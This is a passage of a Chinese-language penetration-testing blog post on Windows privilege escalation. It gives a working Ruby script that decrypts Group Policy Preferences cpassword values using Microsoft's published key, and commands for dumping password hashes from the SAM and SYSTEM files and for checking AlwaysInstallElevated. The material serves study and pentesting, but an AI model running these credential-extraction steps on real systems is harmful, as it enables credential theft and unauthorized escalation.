+<h4 id="组策略首选项文件"><a href="#组策略首选项文件" class="headerlink" title="组策略首选项文件"></a>组策略首选项文件</h4><p>在Windows域环境中, 有时需要从域控下发全局组策略在域内机器上执行, 这时候会用到SYSVOS的共享目录, 共享目录中存放用于执行组策略的账户和加密后的密钥. 该功能在Windows Server 2008中引入, 组策略首选项中指定的账户的凭证被加密存储在Groups.xml文件中, 密码为XML中的<strong>cpassword</strong>字段。常见组策略为难如下所示:</p>
+<ul>
+<li>Services\Services.xml</li>
+<li>ScheduledTasks\ScheduledTasks.xml</li>
+<li>Printers\Printers.xml</li>
+<li>Drives\Drives.xml</li>
+<li>DataSources\DataSources.xml</li>
+</ul>
+<p>微软公开了用于加密的公钥创建并被公开, 因此组策略中的密码可以被破解； 组策略中一般指定Administrator账号, 所以一旦破解便可以用管理员身份登陆主机实现提权。</p>
+<p>Groups.xml文件存储在共享文件中, 任何经过身份验证的用户都可以读取该文件, 因为访问该文件才能够进行组策略更新。 为了利用该问题, 需要寻找groups.xml文件的位置。<br>用于加密存储的公钥如下：</p>
+<figure class="highlight apache"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="attribute">4e</span> <span class="number">99</span> <span class="number">06</span> e8  fc b6 <span class="number">6</span>c c9  fa f4 <span class="number">93</span> <span class="number">10</span>  <span class="number">62</span> <span class="number">0</span>f fe e8</span><br><span class="line"><span class="attribute">f4</span> <span class="number">96</span> e8 <span class="number">06</span>  cc <span class="number">05</span> <span class="number">79</span> <span class="number">90</span>  <span class="number">20</span> <span class="number">9</span>b <span class="number">09</span> a4  <span class="number">33</span> b6 <span class="number">6</span>c <span class="number">1</span>b</span><br></pre></td></tr></table></figure>
+
+<p><strong>破解工具</strong><br><a target="_blank" rel="noopener" href="http://www.sec-1.com/blog/wp-content/uploads/2015/05/gp3finder_v4.0.zip">gp3finder</a><br><a target="_blank" rel="noopener" href="http://www.twitter.com/carnal0wnage">carnal0wnage</a>编写的ruby脚本</p>
+<figure class="highlight ruby"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">require</span> <span class="string">&#x27;rubygems&#x27;</span></span><br><span class="line"><span class="keyword">require</span> <span class="string">&#x27;openssl&#x27;</span></span><br><span class="line"><span class="keyword">require</span> <span class="string">&#x27;base64&#x27;</span></span><br><span class="line"> </span><br><span class="line">encrypted_data = <span class="string">&quot;j1Uyj3Vx8TY9LtLZil2uAuZkFQA/4latT76ZwgdHdhw&quot;</span></span><br><span class="line"> </span><br><span class="line"><span class="keyword">def</span> <span class="title function_">decrypt</span>(<span class="params">encrypted_data</span>)</span><br><span class="line">padding = <span class="string">&quot;=&quot;</span> * (<span class="number">4</span> - (encrypted_data.length % <span class="number">4</span>))</span><br><span class="line">epassword = <span class="string">&quot;<span class="subst">#&#123;encrypted_data&#125;</span><span class="subst">#&#123;padding&#125;</span>&quot;</span></span><br><span class="line">decoded = <span class="title class_">Base64</span>.decode64(epassword)</span><br><span class="line"> </span><br><span class="line">key = <span class="string">&quot;\x4e\x99\x06\xe8\xfc\xb6\x6c\xc9\xfa\xf4\x93\x10\x62\</span></span><br><span class="line"><span class="string">x0f\xfe\xe8\xf4\x96\xe8\x06\xcc\x05\x79\x90\x20\x9b\x09\xa4\</span></span><br><span class="line"><span class="string">x33\xb6\x6c\x1b&quot;</span></span><br><span class="line">aes = <span class="title class_">OpenSSL::Cipher::Cipher</span>.new(<span class="string">&quot;AES-256-CBC&quot;</span>)</span><br><span class="line">aes.decrypt</span><br><span class="line">aes.key = key</span><br><span class="line">plaintext = aes.update(decoded)</span><br><span class="line">plaintext &lt;&lt; aes.final</span><br><span class="line">pass = plaintext.unpack(<span class="string">&#x27;v*&#x27;</span>).pack(<span class="string">&#x27;C*&#x27;</span>) <span class="comment"># UNICODE conversion </span></span><br><span class="line"> </span><br><span class="line"><span class="keyword">return</span> pass</span><br><span class="line"><span class="keyword">end</span> </span><br><span class="line"> </span><br><span class="line">blah = decrypt(encrypted_data)</span><br><span class="line">puts blah</span><br></pre></td></tr></table></figure>
+
+<p><a href="post/windows/gather/credentials/gpp">metasploit</a></p>
+<p><a target="_blank" rel="noopener" href="https://github.com/PowerShellMafia/PowerSploit/blob/dev/Privesc/PowerUp.ps1">PowerShplit</a></p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ Get-CachedGPPPassword //For locally stored GP Files</span><br></pre></td></tr></table></figure>
+
+<h4 id="Windows密钥文件"><a href="#Windows密钥文件" class="headerlink" title="Windows密钥文件"></a>Windows密钥文件</h4><p>Windows系统的账号密码保存在C:&#x2F;Windows&#x2F;System32&#x2F;config目录下的SYSTEM、SAM文件中，通过samdump2可以将密钥提取出来。</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ samdump2 SYSTEM SAM -o /tmp/ntlm_hash.txt</span><br></pre></td></tr></table></figure>
+
+<h3 id="0x26-错误配置"><a href="#0x26-错误配置" class="headerlink" title="0x26 错误配置"></a>0x26 错误配置</h3><p>Windows系统的复杂性导致了出现错误配置的可能行，该部分对系统的错误配置可能导致提权的方法进行研究和总结。</p>
+<h4 id="AlwaysInstallElevated"><a href="#AlwaysInstallElevated" class="headerlink" title="AlwaysInstallElevated"></a>AlwaysInstallElevated</h4><p>该配置译为总是以高权限安装，在Windows 2000及以上可用；该配置作用于通过windows installer安装的应用程序，如果指了AlwaysInstallElevalted, 则普通用户安装应用程序文件时，将以本地系统管理员(NT AUTHORITY\SYSTEM)的权限进行安装，可安装提权msi程序进行提权。该配置默认为未配置，微软<strong>强烈建议</strong>不要开启此配置，所以请关闭此配置。<br>查看该配置状态的方法：</p>
+<ol>
+<li><p>打开cmd运行gpedit.msc，在”计算机配置(Computer Configuration)” - “管理模版(Administrative Templates)” - “windows组件(Windows Components)” - “Windows Installer”中可以找到”永远以高权限进行安装(Always install with elevated)”，右键选中”属性”即可看到当前配置<br><img src="/windows%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F%E6%80%9D%E8%B7%AF/alwaysinstallelasted_gpedit.png" alt="gpedit"></p>
+</li>
+<li><p>查注册表”HKEY_CURRENT_USER”和”HKEY_LOCAL_MACHINE”中的”Software” - “Policies” - “Microsoft” - “Windows” - “Installer”下是否有”EnableAdminTSRemote”键，如果存在且值不等于0则可以提权；否则无法提权。<br><img src="/windows%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F%E6%80%9D%E8%B7%AF/alwaysinstallelasted_regedit.png" alt="regedit"></p>
+</li>
+</ol>
+<figure class="highlight dart"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"># <span class="title class_">This</span> will only work <span class="keyword">if</span> both registry keys contain <span class="string">&quot;AlwaysInstallElevated&quot;</span> <span class="keyword">with</span> DWORD values of <span class="number">1</span>.</span><br><span class="line"></span><br><span class="line">C:\<span class="title class_">Windows</span>\system32&gt; reg query HKLM\SOFTWARE\<span class="title class_">Policies</span>\<span class="title class_">Microsoft</span>\<span class="title class_">Windows</span>\<span class="title class_">Installer</span>\<span class="title class_">AlwaysInstallElevated</span></span><br><span class="line">C:\<span class="title class_">Windows</span>\system32&gt; reg query HKCU\SOFTWARE\<span class="title class_">Policies</span>\<span class="title class_">Microsoft</span>\<span class="title class_">Windows</span>\<span class="title class_">Installer</span>\<span class="title class_">AlwaysInstallElevated</span></span><br></pre></td></tr></table></figure>
+
+<h4 id="参考文章-1"><a href="#参考文章-1" class="headerlink" title="参考文章"></a>参考文章</h4><p><a target="_blank" rel="noopener" href="http://secvue.com/using-powerup-with-unquoted-service-paths/">using-powerup-with-unquoted-service-paths</a><br><a target="_blank" rel="noopener" href="https://www.gracefulsecurity.com/privesc-unquoted-service-path/">privesc-unquoted-service-path</a><br>youtube - Windows Privilege Escalation<br><a target="_blank" rel="noopener" href="https://pentestlab.blog/tag/cpassword/">Group Policy Preferences</a><br><a target="_blank" rel="noopener" href="https://github.com/PowerShellMafia/PowerSploit/blob/dev/Privesc/PowerUp.ps1">PowerUp</a><br><a target="_blank" rel="noopener" href="https://www.hackingarticles.in/windows-privilege-escalation-alwaysinstallelevated/">windows-privilege-escalation-alwaysinstallelevated</a><br><a target="_blank" rel="noopener" href="https://www.fuzzysecurity.com/tutorials/16.html">Windows渗透资料</a><br><a target="_blank" rel="noopener" href="http://synjunkie.blogspot.com/2008/03/command-line-ninjitsu.html">Ninjitsu</a><br><a target="_blank" rel="noopener" href="http://www.computerhope.com/wmic.htm">Ninjitsu</a><br><a target="_blank" rel="noopener" href="https://www.fuzzysecurity.com/tutorials/files/wmic_info.rar">wmic_info.bat</a><br><a target="_blank" rel="noopener" href="https://www.fuzzysecurity.com/tutorials/files/Win7.html">Badly patched</a><br><a target="_blank" rel="noopener" href="https://pentest.blog/windows-privilege-escalation-methods-for-pentesters/">Windows Privilege Escalation Methods for Pentesters</a><br><a target="_blank" rel="noopener" href="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Windows%20-%20Privilege%20Escalation.md">Windows - Privilege Escalation</a><br><a target="_blank" rel="noopener" href="https://medium.com/@rahmatnurfauzi/windows-privilege-escalation-scripts-techniques-30fa37bd194">tools</a><br><a target="_blank" rel="noopener" href="https://www.absolomb.com/2018-01-26-Windows-Privilege-Escalation-Guide/">Windows Privilege Escalation Guide</a><br><a target="_blank" rel="noopener" href="https://www.trustwave.com/en-us/resources/blogs/spiderlabs-blog/my-5-top-ways-to-escalate-privileges/">my-5-top-ways-to-escalate-privileges</a><br><a target="_blank" rel="noopener" href="https://azeria-labs.com/privilege-escalation/">escalate-privilege-with-cve</a><br><a target="_blank" rel="noopener" href="https://adsecurity.org/?p=3658">域用户组详解</a></p>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/MS-Sql/" rel="tag"># MS-Sql</a>
+              <a href="/tags/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86/" rel="tag"># 信息收集</a>
+              <a href="/tags/pass-the-hash/" rel="tag"># pass the hash</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/hacktools-for-windows.html" rel="prev" title="Hacktools for Windows">
+                  <i class="fa fa-angle-left"></i> Hacktools for Windows
+                </a>
+            </div>
+            <div class="post-nav-item">
+                <a href="/how-get-a-reverse-shell.html" rel="next" title="How Get a Reverse Shell">
+                  How Get a Reverse Shell <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+    <div class="comments utterances-container"></div>
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 2017 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">owefsad</span>
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="back-to-top" role="button" aria-label="返回顶部">
+    <i class="fa fa-arrow-up fa-lg"></i>
+    <span>0%</span>
+  </div>
+  <div class="reading-progress-bar"></div>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+<script class="next-config" data-name="utterances" type="application/json">{"enable":true,"repo":"owefsad/blog-comments","issue_term":"pathname","theme":"preferred-color-scheme"}</script>
+<script src="/js/third-party/comments/utterances.js" defer></script>
+<button id="theme-toggle" class="theme-toggle" type="button" aria-label="切换深色模式" aria-pressed="false">
+  <svg class="tt-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" aria-hidden="true">
+    <circle cx="12" cy="12" r="4.2"/>
+    <path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+  </svg>
+  <svg class="tt-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+    <path d="M20.8 13.2A8.6 8.6 0 1 1 10.8 3.2a6.7 6.7 0 0 0 10 10z"/>
+  </svg>
+</button>
+<script class="theme-toggle-script">
+  (function () {
+    var root = document.documentElement;
+    var btn = document.getElementById('theme-toggle');
+    if (!btn) return;
+
+    function apply(mode) {
+      root.setAttribute('data-theme', mode);
+      root.style.colorScheme = mode;
+      btn.setAttribute('aria-pressed', mode === 'dark' ? 'true' : 'false');
+      btn.setAttribute('aria-label', mode === 'dark' ? '切换到浅色模式' : '切换到深色模式');
+    }
+
+    btn.addEventListener('click', function () {
+      var next = root.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+      try { localStorage.setItem('site-theme', next); } catch (e) {}
+      apply(next);
+    });
+
+    var media = window.matchMedia('(prefers-color-scheme: dark)');
+    var onChange = function (e) {
+      var stored = null;
+      try { stored = localStorage.getItem('site-theme'); } catch (err) {}
+      if (!stored) apply(e.matches ? 'dark' : 'light');
+    };
+    if (media.addEventListener) media.addEventListener('change', onChange);
+    else if (media.addListener) media.addListener(onChange);
+  })();
+</script>
+
+</body>
+</html>
